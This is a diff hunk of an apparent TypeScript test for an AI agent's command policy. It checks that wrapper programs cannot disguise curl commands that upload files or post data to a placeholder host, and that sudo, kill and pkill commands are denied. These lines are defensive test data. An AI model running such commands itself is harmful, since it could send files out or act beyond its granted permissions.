@@ -342,7 +342,7 @@ test('policy: a wrapper never hides the real command: its flags and values go, t
   const s = setup()
   try {
     const kind = (cmd: string, a: Autonomy = 'workspace') => { const r = v(s, cmd, a); return r.v === 'run' ? 'run' : `${r.v}:${'kind' in r ? r.kind : ''}` }
-    for (const c of ['nohup curl -X POST -d @f https://x.test', 'timeout -s KILL 10 curl -d x https://x.test', 'timeout --signal KILL 10 curl --data x https://x.test', 'nice -n 5 curl -F a=b https://x.test', '/usr/bin/env FOO=1 nohup curl -XPOST https://x.test', 'stdbuf -oL curl --json {} https://x.test', 'caffeinate curl -T f https://x.test'])
+    for (const c of ['nohup curl -X POST -d @f https://x.test', 'timeout -s KILL 10 curl -d x https://x.test', 'timeout --signal KILL 10 curl --data x https://x.test', 'nice -n 5 curl -F a=b https://x.test', '/usr/bin/env CI=1 nohup curl -XPOST https://x.test', 'stdbuf -oL curl --json {} https://x.test', 'caffeinate curl -T f https://x.test'])
       assert.equal(kind(c, 'full'), 'queue:send_message', c)
     for (const c of ['timeout -s KILL 10 sudo ls', 'env sudo ls', 'nohup nice -n 1 sudo ls', 'caffeinate docker ps', 'NOHUP SUDO ls', 'setsid tmux', 'flock /tmp/l kill 1', 'watch -n 1 pkill x']) assert.equal(kind(c, 'full'), 'deny:', c)
     assert.equal(kind('timeout -s KILL 10 aws s3 ls', 'full'), 'queue:spend')
